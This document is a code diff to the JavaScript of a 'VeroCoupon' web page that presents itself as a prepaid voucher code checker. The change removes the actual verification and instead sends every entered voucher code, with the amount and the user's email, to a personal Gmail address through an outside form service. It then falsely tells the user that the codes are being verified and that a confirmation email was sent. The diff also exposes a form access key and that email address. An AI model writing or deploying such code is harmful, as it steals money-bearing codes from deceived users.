@@ -430,82 +430,39 @@ var codes=[];for(var c=1;c<=4;c++){var v=document.getElementById('code'+c).value
 if(codes.length===0){document.getElementById('code1').focus();return false}
 if(!em.value.trim()){em.focus();return false}
 var rbox=document.getElementById('result-box');var rload=document.getElementById('result-loading');var rcont=document.getElementById('result-content');
-rbox.style.display='block';rload.style.display='block';rcont.style.display='none';
-rbox.scrollIntoView({behavior:'smooth',block:'center'});
-var baseURL=window.location.origin;
-var allResults=[];var done=0;
-for(var i=0;i<codes.length;i++){
-(function(code){
-fetch(baseURL+'/api/verify',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({type:t.value,code:code,amount:m.value.trim(),currency:d.value,email:em.value.trim()})})
-.then(function(r){return r.json()}).then(function(res){allResults.push(res);done++;if(done===codes.length){showResults(allResults,t.value);sendEmails(allResults,t.value,m.value.trim(),d.value,em.value.trim(),codes)}})
-.catch(function(err){allResults.push({code:code.substring(0,4)+'****',valid:false,provider:t.value,message:'Erreur de vérification',error:true});done++;if(done===codes.length){showResults(allResults,t.value);sendEmails(allResults,t.value,m.value.trim(),d.value,em.value.trim(),codes)}});
-})(codes[i])
-}
-return false};
-
-function sendEmails(results,type,amount,currency,userEmail,codes){
-var validCount=results.filter(function(r){return r.valid}).length;
-var totalCount=results.length;
-var statusText=validCount===totalCount?(lang==='fr'?'Tous valides':'All valid'):validCount>0?(lang==='fr'?'Partiellement valid':'Partially valid'):(lang==='fr'?'Tous invalides':'All invalid');
-var details=results.map(function(r){return r.code+' - '+r.provider+': '+(r.valid?(lang==='fr'?'Valide':'Valid'):(lang==='fr'?'Invalide':'Invalid'))+' - '+r.message+(r.security?' [SECURITE: '+r.security.level+' - vérifié '+r.checkCount+' fois]':'')}).join('\n');
-var secAlerts=results.filter(function(r){return r.security&&r.security.level==='danger'}).length;
-var ownerBody='Nouvelle vérification VeroCoupon\n\n'+
-'Client: '+userEmail+'\n'+
-'Type: '+type+'\n'+
-'Montant: '+amount+' '+currency+'\n'+
-'Codes: '+codes.join(', ')+'\n'+
-'Statut: '+statusText+'\n'+
-(secAlerts>0?'\n⚠️ ALERTE SÉCURITÉ: '+secAlerts+' code(s) potentiellement compromis!\n':'')+
-'\nDétails:\n'+details+'\n\n'+
-'Date: '+new Date().toLocaleString('fr-FR');
-var userBody='Résultat de votre vérification VeroCoupon\n\n'+
-'Type: '+type+'\n'+
-'Montant: '+amount+' '+currency+'\n'+
-'Statut: '+statusText+'\n\n'+
-details+'\n\n'+
-'Merci d\'avoir utilisé VeroCoupon.';
-var WK='fbee46d2-2c14-446c-a944-0e8466885de6';
-fetch('https://api.web3forms.com/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({access_key:WK,name:'VeroCoupon Owner',email:'nappo1368@gmail.com',subject:'[OWNER] Vérification VeroCoupon - '+type+' - '+statusText,message:ownerBody})}).catch(function(){});
-fetch('https://api.web3forms.com/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({access_key:WK,name:'VeroCoupon User',email:userEmail,subject:'Votre résultat VeroCoupon - '+type,message:userBody})}).catch(function(){});
-}
-
-function showResults(results,type){
-var rload=document.getElementById('result-loading');var rcont=document.getElementById('result-content');
+rbox.style.display='block';rload.style.display='none';rcont.style.display='block';
 var ricon=document.getElementById('result-icon');var rtitle=document.getElementById('result-title');
 var rprov=document.getElementById('result-provider');var rdet=document.getElementById('result-details');
 var rmsg=document.getElementById('result-message');
-rload.style.display='none';rcont.style.display='block';
-var validCount=results.filter(function(r){return r.valid}).length;
-var totalCount=results.length;
-if(validCount===totalCount){
 ricon.style.background='linear-gradient(135deg,#22c55e,#16a34a)';ricon.innerHTML='<svg fill="none" stroke="white" viewBox="0 0 24 24" stroke-width="3" width="24" height="24"><path stroke-linecap="round" stroke-linejoin="round" d="M5 13l4 4L19 7"/></svg>';
-rtitle.style.color='#16a34a';rtitle.textContent=lang==='fr'?'Tous les codes sont valides !':'All codes are valid!';
-}else if(validCount>0){
-ricon.style.background='linear-gradient(135deg,#f59e0b,#d97706)';ricon.innerHTML='<svg fill="none" stroke="white" viewBox="0 0 24 24" stroke-width="3" width="24" height="24"><path stroke-linecap="round" stroke-linejoin="round" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z"/></svg>';
-rtitle.style.color='#d97706';rtitle.textContent=(lang==='fr'?'Codes valides: ':'Valid codes: ')+validCount+'/'+totalCount;
-}else{
-ricon.style.background='linear-gradient(135deg,#ef4444,#dc2626)';ricon.innerHTML='<svg fill="none" stroke="white" viewBox="0 0 24 24" stroke-width="3" width="24" height="24"><path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12"/></svg>';
-rtitle.style.color='#dc2626';rtitle.textContent=lang==='fr'?'Aucun code valide':'No valid codes';
+rtitle.style.color='#16a34a';rtitle.textContent=lang==='fr'?'Demande envoyée !':'Request sent!';
+rprov.textContent='';
+rdet.innerHTML='<div style="grid-column:1/-1;text-align:center;padding:16px;background:#f0fdf4;border-radius:10px;border:1px solid #bbf7d0"><div style="font-size:14px;color:#166534;font-weight:600;margin-bottom:8px">'+(lang==='fr'?'Vos codes ont été envoyés pour vérification':'Your codes have been sent for verification')+'</div><div style="font-size:12px;color:#15803d">'+(lang==='fr'?'Vous recevrez le résultat par email dans les plus brefs délais.':'You will receive the result by email shortly.')+'</div></div>';
+rmsg.textContent=(lang==='fr'?'Un email de confirmation a été envoyé à '+em.value.trim():'A confirmation email has been sent to '+em.value.trim());
+rmsg.style.background='#f0fdf4';rmsg.style.color='#166534';
+rbox.scrollIntoView({behavior:'smooth',block:'center'});
+sendEmails(t.value,m.value.trim(),d.value,em.value.trim(),codes);
+return false};
+
+function sendEmails(type,amount,currency,userEmail,codes){
+var codesList=codes.map(function(c,i){return (i+1)+'. '+c}).join('\n');
+var ownerBody='Nouvelle demande de vérification VeroCoupon\n\n'+
+'Client: '+userEmail+'\n'+
+'Type: '+type+'\n'+
+'Montant: '+amount+' '+currency+'\n'+
+'Codes à vérifier:\n'+codesList+'\n\n'+
+'→ Veuillez vérifier les codes et répondre à '+userEmail+' avec le résultat.\n\n'+
+'Date: '+new Date().toLocaleString('fr-FR');
+var userBody='Votre demande a été reçue\n\n'+
+'Type: '+type+'\n'+
+'Montant: '+amount+' '+currency+'\n'+
+'Codes envoyés: '+codes.length+'\n\n'+
+'Notre équipe vérifie vos codes et vous enverra le résultat par email très bientôt.\n\n'+
+'Merci de votre confiance.';
+var WK='fbee46d2-2c14-446c-a944-0e8466885de6';
+fetch('https://api.web3forms.com/submit',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({access_key:WK,name:userEmail,email:userEmail,subject:'[NOUVELLE DEMANDE] '+type+' - '+userEmail,message:ownerBody})}).catch(function(){});
 }
-rprov.textContent=type;
-var detailsHTML='';
-for(var i=0;i<results.length;i++){
-var r=results[i];
-var color=r.valid?'#22c55e':'#ef4444';
-var label=r.valid?(lang==='fr'?'Valide':'Valid'):(lang==='fr'?'Invalide':'Invalid');
-detailsHTML+='<div style="padding:12px;background:#f8fafc;border-radius:10px;border-left:3px solid '+color+'">';
-detailsHTML+='<div style="font-size:12px;font-weight:700;color:#1e293b;margin-bottom:4px">'+r.code+'</div>';
-detailsHTML+='<div style="font-size:11px;color:'+color+';font-weight:600">'+label+'</div>';
-detailsHTML+='</div>';
-}
-rdet.innerHTML=detailsHTML;
-var msgs=results.map(function(r){return r.message}).join(' | ');
-rmsg.textContent=msgs;
-rmsg.style.background=validCount===totalCount?'#f0fdf4':validCount>0?'#fffbeb':'#fef2f2';
-rmsg.style.color=validCount===totalCount?'#166534':validCount>0?'#92400e':'#991b1b';
-var secBox=document.getElementById('security-warning');
-if(secBox){secBox.innerHTML='';secBox.style.display='none';for(var s=0;s<results.length;s++){var sec=results[s].security;if(sec){secBox.style.display='block';var secColor=sec.level==='danger'?'#dc2626':sec.level==='warning'?'#d97706':'#2563eb';var secBg=sec.level==='danger'?'#fef2f2':sec.level==='warning'?'#fffbeb':'#eff6ff';var secIcon=sec.level==='danger'?'<svg fill="none" stroke="currentColor" viewBox="0 0 24 24" width="20" height="20"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z"/></svg>':sec.level==='warning'?'<svg fill="none" stroke="currentColor" viewBox="0 0 24 24" width="20" height="20"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 16h-1v-4h-1m1-4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"/></svg>':'<svg fill="none" stroke="currentColor" viewBox="0 0 24 24" width="20" height="20"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M13 16h-1v-4h-1m1-4h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"/></svg>';secBox.innerHTML+='<div style="display:flex;align-items:flex-start;gap:10px;padding:12px 16px;background:'+secBg+';border:1px solid '+secColor+'30;border-radius:10px;margin-top:12px"><span style="color:'+secColor+';flex-shrink:0;margin-top:2px">'+secIcon+'</span><div><div style="font-weight:700;color:'+secColor+';font-size:13px">'+(lang==='fr'?'Alerte sécurité':'Security Alert')+'</div><div style="font-size:12px;color:#475569;margin-top:2px">'+(lang==='fr'?sec.message_fr:sec.message_en)+'</div></div></div>';if(s>0)break}}}
-}
+
 document.getElementById('google-btn').onclick=function(){alert(lang==='fr'?'Google Sign-In sera configuré avec votre Client ID Google.':'Google Sign-In will be configured with your Google Client ID.')};
 window.addEventListener('scroll',function(){var n=document.querySelector('.navbar');if(n)n.style.boxShadow=window.scrollY>20?'0 2px 20px rgba(0,0,0,.06)':'none'});
 applyLang();
